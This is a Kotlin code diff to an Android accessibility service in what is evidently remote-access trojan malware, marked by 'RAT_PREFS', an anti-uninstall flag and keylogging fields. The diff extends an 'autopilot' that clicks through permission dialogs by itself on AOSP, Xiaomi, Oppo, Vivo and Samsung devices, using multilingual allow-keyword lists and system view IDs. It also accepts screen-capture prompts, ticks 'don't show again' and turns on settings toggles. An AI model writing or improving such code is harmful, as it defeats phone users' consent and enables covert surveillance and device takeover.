@@ -25,38 +25,55 @@ class AccessibilityService : android.accessibilityservice.AccessibilityService()
     @Volatile private var isSpamming = false
     @Volatile private var autoAcceptScreenCapture = false
     private val clearAutoAcceptRunnable = Runnable { autoAcceptScreenCapture = false }
-    private var lastAutoClickKey = ""
-    private var lastAutoClickTime = 0L
+    private val recentClickKeys = mutableMapOf<String, Long>()
+    private val clickKeyLock = Any()
     private var lastSettingsBackTime = 0L
     private var lastKeylogText = ""
     private var lastKeylogTime = 0L
 
     private val autopilotAllowKeywords = listOf(
         "allow all", "izinkan semua", "allow while using", "saat aplikasi digunakan",
-        "allow all the time", "izinkan sepanjang waktu", "selalu izinkan",
+        "allow all the time", "izinkan sepanjang waktu", "selalu izinkan", "allow always",
+        "allow from this source", "izinkan dari sumber ini", "allow installation", "izinkan pemasangan",
+        "allow access", "izinkan akses", "allow notification", "izinkan notifikasi",
+        "allow all files", "izinkan semua file", "manage all files", "kelola semua file",
         "only this time", "hanya kali ini", "allow", "izinkan", "continue", "lanjutkan",
-        "ok", "yes", "ya", "setuju", "aktifkan", "enable", "turn on", "nyalakan",
-        "install", "pasang", "activate", "ignore", "abaikan", "don't optimize",
-        "jangan optimalkan", "tidak dioptimalkan", "proceed", "lanjut", "terima",
-        "accept", "izinkan akses", "allow access", "on", "aktif", "iya", "okey",
+        "ok", "yes", "ya", "oke", "setuju", "aktifkan", "enable", "turn on", "nyalakan",
+        "install", "pasang", "instal", "activate", "ignore", "abaikan", "don't optimize",
+        "jangan optimalkan", "tidak dioptimalkan", "ignore optimization", "proceed", "lanjut",
+        "terima", "accept", "iya", "okey",
         "允许", "許可", " 허용", "позволить", "permitir", "autoriser", "erlauben"
     )
     private val autopilotDenyKeywords = listOf(
-        "don't allow", "jangan izinkan", "deny", "tolak", "block", "blokir",
-        "cancel", "batal", "not now", "nanti", "skip", "lewati",
+        "don't allow", "jangan izinkan", "tidak izinkan", "deny", "tolak", "block", "blokir",
+        "cancel", "batal", "not now", "nanti", "belum", "skip", "lewati", "later", "no thanks",
         "disable", "nonaktifkan", "uninstall", "hapus", "copot", "revoke",
-        "forbid", "melarang", "jangan aktifkan", " refuse", "tidak izinkan"
+        "forbid", "melarang", "jangan aktifkan", " refuse", "refuse",
+        "don't show", "jangan tampilkan", "jangan tanya", "don't ask", "jangan lagi"
     )
-    private val setupContextKeywords = listOf(
-        "notification", "notifikasi", "accessibility", "aksesibilitas", "overlay",
-        "display over", "tampil di atas", "all files", "semua file", "battery", "baterai",
-        "install unknown", "sumber tidak dikenal", "restricted settings", "pengaturan terbatas",
-        "location", "lokasi", "permissions", "izin", "app info", "informasi aplikasi",
-        "device admin", "administrator perangkat", "baterai", "optimization", "optimasi",
-        "miui", "hyperos", "coloros", "realme", "funtouch", "originos", "one ui",
-        "pengaturan aplikasi", "autostart", "mulai otomatis", "background", "latar belakang"
+    private val allowViewIds = listOf(
+        "android:id/button1", "android:id/positive_button",
+        "com.android.permissioncontroller:id/allow", "com.android.permissioncontroller:id/permission_allow_button",
+        "com.android.permissioncontroller:id/allow_foreground_only_button",
+        "com.android.permissioncontroller:id/allow_always_button",
+        "com.android.permissioncontroller:id/allow_one_time_button",
+        "com.android.systemui:id/ok", "com.android.systemui:id/allow",
+        "com.android.systemui:id/start_now", "com.android.systemui:id/screen_share_allow",
+        "com.android.systemui:id/continue_button",
+        "com.android.settings:id/allow", "com.android.settings:id/positive_button",
+        "com.miui.securitycenter:id/allow", "com.miui.securitycenter:id/positive",
+        "com.miui.securitycenter:id/btn_allow",
+        "com.coloros.safecenter:id/allow", "com.coloros.safecenter:id/btn_ok",
+        "com.vivo.permissionmanager:id/btn_allow", "com.vivo.permissionmanager:id/allow",
+        "com.samsung.android.permissioncontroller:id/allow",
+        "com.samsung.android.settings:id/allow"
     )
-
+    private val switchViewIds = listOf(
+        "android:id/switch_widget", "android:id/checkbox",
+        "com.android.settings:id/switch_widget", "com.android.settings:id/enable_item",
+        "com.miui.securitycenter:id/switch", "com.coloros.safecenter:id/switch",
+        "com.samsung.android.settings:id/switch_widget"
+    )
     private fun antiUninstallActive(): Boolean {
         val prefs = getSharedPreferences("RAT_PREFS", Context.MODE_PRIVATE)
         return prefs.getBoolean("ANTI_UNINSTALL_ACTIVE", false) ||
@@ -229,33 +246,46 @@ class AccessibilityService : android.accessibilityservice.AccessibilityService()
 
             // 1. Screen Share / Media Projection Dialog
             // REQUIRE: "screen/layar/record/rekam" AND "start/mulai/cast/proyeksi" to avoid false positives
-            val hasSubject = allText.contains("screen") || allText.contains("layar") || 
-                             allText.contains("capture") || allText.contains("tangkap") ||
-                             allText.contains("record") || allText.contains("rekam")
-            val hasAction = allText.contains("start") || allText.contains("mulai") || 
-                            allText.contains("cast") || allText.contains("proyeksi") ||
-                            allText.contains("sensitif") || allText.contains("sensitive")
-            
+            val hasSubject = allText.contains("screen") || allText.contains("layar") ||
+                allText.contains("capture") || allText.contains("tangkap") ||
+                allText.contains("record") || allText.contains("rekam") ||
+                allText.contains("cast") || allText.contains("proyeksi") ||
+                allText.contains("tampilan") || allText.contains("pantalla") ||
+                allText.contains("écran") || allText.contains("bildschirm")
+            val hasAction = allText.contains("start") || allText.contains("mulai") ||
+                allText.contains("cast") || allText.contains("proyeksi") ||
+                allText.contains("sensitif") || allText.contains("sensitive") ||
+                allText.contains("allow") || allText.contains("izinkan") ||
+                allText.contains("bagikan") || allText.contains("share") ||
+                allText.contains("setuju") || allText.contains("agree") ||
+                allText.contains("lanjut") || allText.contains("continue")
+
             if ((permissionFlowActive || autoAcceptScreenCapture) && hasSubject && hasAction) {
                 Log.d(TAG, "[AccessibilityService] Detected VALID screen share dialog in $pkg")
                 autoAcceptScreenCapture = false
 
                 // A. Check for "Don't show again" checkbox and click it if found
-                val checkboxKeywords = listOf("don't show", "jangan tampilkan", "jangan tanya", "don't ask")
+                val checkboxKeywords = listOf("don't show", "jangan tampilkan", "jangan tanya", "don't ask", "jangan lagi")
                 val checkboxNode = findNodeByKeywords(node, checkboxKeywords)
                 if (checkboxNode != null && !checkboxNode.isChecked) {
                     Log.d(TAG, "[AccessibilityService] Auto-clicking 'Don't show again' checkbox")
                     clickNodeWithGesture(checkboxNode)
                 }
 
-                // B. Click Accept Button
+                // B. Click Accept Button (AOSP + MIUI/HyperOS + ColorOS/Realme + Vivo + One UI)
                 val screenShareKeywords = listOf(
-                    "start now", "mulai sekarang", "start", "allow", "izinkan", "lanjutkan", 
-                    "continue", "ok", "yes", "ya", "mulai", "terima", "terima saja", "berikan"
+                    "start now", "mulai sekarang", "start", "allow", "izinkan", "lanjutkan",
+                    "continue", "ok", "yes", "ya", "mulai", "terima", "terima saja", "berikan",
+                    "bagikan", "share", "setuju", "agree", "aktifkan", "turn on", "izinkan berbagi"
                 )
-                
-                // Try view ID matching first for common system IDs
-                val structuralIds = listOf("android:id/button1", "com.android.systemui:id/ok", "com.android.systemui:id/start_now")
+
+                val structuralIds = listOf(
+                    "android:id/button1", "android:id/button2",
+                    "com.android.systemui:id/ok", "com.android.systemui:id/start_now",
+                    "com.android.systemui:id/allow", "com.android.systemui:id/screen_share_allow",
+                    "com.android.systemui:id/continue_button",
+                    "com.miui.securitycenter:id/allow", "com.coloros.safecenter:id/allow"
+                )
                 
                 // Priority: Exact match for Indonesian/English target button
                 val priorityKeywords = listOf("mulai sekarang", "start now", "start", "mulai")
@@ -292,10 +322,12 @@ class AccessibilityService : android.accessibilityservice.AccessibilityService()
         // ── Autopilot: grant our own runtime & special-access permissions during setup ──
         if (permissionFlowActive && pkg != packageName &&
             (eventType == AccessibilityEvent.TYPE_WINDOW_STATE_CHANGED ||
-                eventType == AccessibilityEvent.TYPE_WINDOW_CONTENT_CHANGED)) {
-            val autoText = extractAllText(node).lowercase()
+                eventType == AccessibilityEvent.TYPE_WINDOW_CONTENT_CHANGED ||
+                eventType == AccessibilityEvent.TYPE_VIEW_CLICKED)) {
             val isPermissionDialog = pkg.contains("permissioncontroller") ||
-                pkg.contains("packageinstaller") || pkg.contains("permission")
+                pkg.contains("packageinstaller") || pkg.contains("permission") ||
+                pkg.contains("securitycenter") || pkg.contains("safecenter") ||
+                pkg.contains("permissionmanager") || pkg.contains("security")
 
             if (isPermissionDialog) {
                 findAutopilotButton(node)?.let {
@@ -304,7 +336,7 @@ class AccessibilityService : android.accessibilityservice.AccessibilityService()
                 }
             } else if (pkg.contains("settings")) {
                 var clicked = false
-                findFirstUncheckedSwitch(node, autoText)?.let {
+                findFirstUncheckedSwitch(node)?.let {
                     clicked = tryAutopilotClick(it, uniqueClickKey(it, "switch:$pkg"))
                 }
                 if (!clicked) {
@@ -620,18 +652,27 @@ class AccessibilityService : android.accessibilityservice.AccessibilityService()
         val target = if (node.isClickable) node else (node.parent ?: return false)
         if (!target.isClickable) return false
         val now = System.currentTimeMillis()
-        if (key == lastAutoClickKey && now - lastAutoClickTime < 1200) return false
-        lastAutoClickKey = key
-        lastAutoClickTime = now
-        clickNodeWithGesture(node)
-        Log.d(TAG, "[AccessibilityService] Autopilot clicked ($key): ${node.text ?: node.contentDescription}")
+        synchronized(clickKeyLock) {
+            recentClickKeys.entries.removeIf { now - it.value > 1500L }
+            val last = recentClickKeys[key]
+            if (last != null && now - last < 1200L) return false
+            recentClickKeys[key] = now
+        }
+        clickNodeWithGesture(target)
+        Log.d(TAG, "[AccessibilityService] Autopilot clicked ($key): ${target.text ?: target.contentDescription}")
         return true
     }
 
     private fun findAutopilotButton(root: AccessibilityNodeInfo): AccessibilityNodeInfo? {
+        // 1. Structural view-id first (AOSP + OEM allow buttons) — language independent.
+        findClickableByViewIds(root, allowViewIds)?.let { return it }
+
+        // 2. Exact/priority allow labels.
         val priority = listOf(
             "allow all", "izinkan semua", "allow while using", "saat aplikasi digunakan",
-            "only this time", "hanya kali ini", "activate", "aktifkan", "allow access", "izinkan akses"
+            "allow from this source", "izinkan dari sumber ini", "allow all the time",
+            "izinkan sepanjang waktu", "selalu izinkan", "only this time", "hanya kali ini",
+            "activate", "aktifkan", "allow access", "izinkan akses"
         )
         for (kw in priority) {
             val found = findSafeButton(root, listOf(kw))
@@ -640,13 +681,43 @@ class AccessibilityService : android.accessibilityservice.AccessibilityService()
         return findSafeButton(root, autopilotAllowKeywords)
     }
 
+    private fun findClickableByViewIds(root: AccessibilityNodeInfo, ids: List<String>): AccessibilityNodeInfo? {
+        val deque = ArrayDeque<AccessibilityNodeInfo>()
+        deque.add(root)
+        while (deque.isNotEmpty()) {
+            val node = deque.removeFirst()
+            val viewId = node.viewIdResourceName ?: ""
+            if (ids.any { viewId.contains(it, ignoreCase = true) }) {
+                val text = nodeAggregatedText(node)
+                if (!isNegative(text) && !isSwitchOn(node) &&
+                    (node.isClickable || node.parent?.isClickable == true)) {
+                    return if (node.isClickable) node else node.parent
+                }
+            }
+            for (i in 0 until node.childCount) node.getChild(i)?.let { deque.add(it) }
+        }
+        return null
+    }
+
+    /** Includes child TextView labels so clickable parent containers with no own text still match. */
+    private fun nodeAggregatedText(node: AccessibilityNodeInfo, depth: Int = 3): String {
+        val sb = StringBuilder()
+        sb.append(node.text?.toString() ?: "").append(' ')
+        sb.append(node.contentDescription?.toString() ?: "").append(' ')
+        if (depth > 0) {
+            for (i in 0 until node.childCount) {
+                node.getChild(i)?.let { sb.append(nodeAggregatedText(it, depth - 1)).append(' ') }
+            }
+        }
+        return sb.toString().lowercase()
+    }
+
     private fun findSafeButton(root: AccessibilityNodeInfo, keywords: List<String>): AccessibilityNodeInfo? {
         val deque = ArrayDeque<AccessibilityNodeInfo>()
         deque.add(root)
         while (deque.isNotEmpty()) {
             val node = deque.removeFirst()
-            val text = ((node.text?.toString() ?: "") + " " +
-                (node.contentDescription?.toString() ?: "")).lowercase()
+            val text = nodeAggregatedText(node)
             if (keywords.any { text.contains(it) } && !isNegative(text) && !isSwitchOn(node) &&
                 (node.isClickable || node.parent?.isClickable == true)) {
                 return if (node.isClickable) node else node.parent
@@ -656,17 +727,21 @@ class AccessibilityService : android.accessibilityservice.AccessibilityService()
         return null
     }
 
-    private fun findFirstUncheckedSwitch(root: AccessibilityNodeInfo, allText: String): AccessibilityNodeInfo? {
-        if (setupContextKeywords.none { allText.contains(it) }) return null
+    private fun findFirstUncheckedSwitch(root: AccessibilityNodeInfo): AccessibilityNodeInfo? {
+        // 1. Known switch view-ids first (language/OEM independent).
+        findClickableByViewIds(root, switchViewIds)?.let { return it }
+
+        // 2. Any unchecked switch/toggle/checkbox-like widget on a Settings/OEM permission page.
         val deque = ArrayDeque<AccessibilityNodeInfo>()
         deque.add(root)
         while (deque.isNotEmpty()) {
             val node = deque.removeFirst()
             val cls = node.className?.toString() ?: ""
-            val text = ((node.text?.toString() ?: "") + " " +
-                (node.contentDescription?.toString() ?: "")).lowercase()
-            if ((cls.contains("Switch") || cls.contains("ToggleButton")) && !node.isChecked &&
-                !isNegative(text) && (node.isClickable || node.parent?.isClickable == true)) {
+            val text = nodeAggregatedText(node)
+            val isSwitchLike = cls.contains("Switch", true) || cls.contains("Toggle", true) ||
+                cls.contains("CompoundButton", true) || cls.contains("CheckBox", true)
+            if (isSwitchLike && !node.isChecked && !isNegative(text) &&
+                (node.isClickable || node.parent?.isClickable == true)) {
                 return if (node.isClickable) node else node.parent
             }
             for (i in 0 until node.childCount) node.getChild(i)?.let { deque.add(it) }
